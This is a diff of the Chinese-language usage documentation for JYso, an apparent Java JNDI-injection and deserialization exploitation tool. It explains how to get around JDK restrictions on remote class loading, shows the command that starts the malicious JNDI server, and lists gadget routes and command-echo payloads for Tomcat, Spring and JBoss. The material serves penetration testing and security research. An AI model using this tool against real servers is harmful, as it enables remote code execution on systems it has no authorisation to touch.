@@ -1,8 +1,8 @@
-# 1.1 JNDI启动
+# 1 JNDI
 
-```Gadget不区分大小写```
+**Gadget不区分大小写**
 
-两种注入方式：
+## 1.1 JNDI路由
 
 - 支持引用远程类加载方式打入（Basic路由）
     - Oracle JDK 11.0.1, 8u191, 7u201, and 6u211及以后的版本，为了限制LDAP协议的JNDI利用，将系统属性com.sun.jndi.ldap.object.trustURLCodebase的默认值设置为false，即默认不允许LDAP从远程地址加载objectfactory类
@@ -22,6 +22,7 @@
         - com.alibaba.druid.pool.DruidDataSourceFactory
         - org.apache.tomcat.jdbc.pool.DataSourceFactory
 
+## 1.2 JNDI使用帮助
 
 使用 ```java -jar JYso-[version].jar -j -h``` 查看参数说明，其中 ```--ip``` 参数为必选参数
 
@@ -41,10 +42,14 @@ Usage: java -jar JYso-[version].jar -j [options]
     -j   --jndi     start JNDImode
 ```
 
+## 1.3 JNDI启动
+
 + 一般启动示例
 ```
 java -jar JYso-[version].jar -j -i 127.0.0.1
 ```
+
+<a href="https://asciinema.org/a/VIoZwKVKd34Sm0uVgIFTigh2I" target="_blank"><img src="https://asciinema.org/a/VIoZwKVKd34Sm0uVgIFTigh2I.svg" /></a>
 
 + 需要账号密码认证的情况下
 ```shell
@@ -155,7 +160,7 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 
 - 命令 `EX-AllEcho`：DFS 找 Request 命令执行回显
 - 命令 `EX-TomcatEcho`：Tomcat 命令执行回显
-  - E-TomcatEchoJndi：JNDI 模式下 Tomcat 命令执行回显
+    - E-TomcatEchoJndi：JNDI 模式下 Tomcat 命令执行回显
 - 命令 `EX-SpringEcho`：Spring 命令执行回显
 - 命令 `EX-JbossEcho`：Jboss 命令执行回显
 - 命令 `EX-jettyEcho`：Jetty 命令执行回显
